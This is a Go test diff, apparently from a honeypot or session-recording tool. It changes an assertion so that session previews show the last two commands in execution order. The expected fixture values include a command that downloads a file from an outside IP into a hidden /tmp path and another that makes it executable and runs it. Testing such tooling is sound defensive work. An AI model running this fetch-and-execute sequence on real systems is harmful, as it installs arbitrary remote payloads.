@@ -213,8 +213,9 @@ func TestSearchStatsAwardsAndPreviews(t *testing.T) {
 	if err != nil {
 		t.Fatalf("session previews: %v", err)
 	}
-	if got := previews[s1ID]; len(got) != 2 || got[0].Input != "uname -a" || got[1].Input != "cat /proc/cpuinfo" {
-		t.Fatalf("expected first two s1 commands, got %+v", got)
+	if got := previews[s1ID]; len(got) != 2 || got[0].Input != "wget http://198.51.100.7/x -O /tmp/.x" ||
+		got[1].Input != "chmod +x /tmp/.x && /tmp/.x" {
+		t.Fatalf("expected last two s1 commands in execution order, got %+v", got)
 	}
 	if len(previews["missing"]) != 0 {
 		t.Fatalf("expected no preview for unknown session, got %+v", previews["missing"])
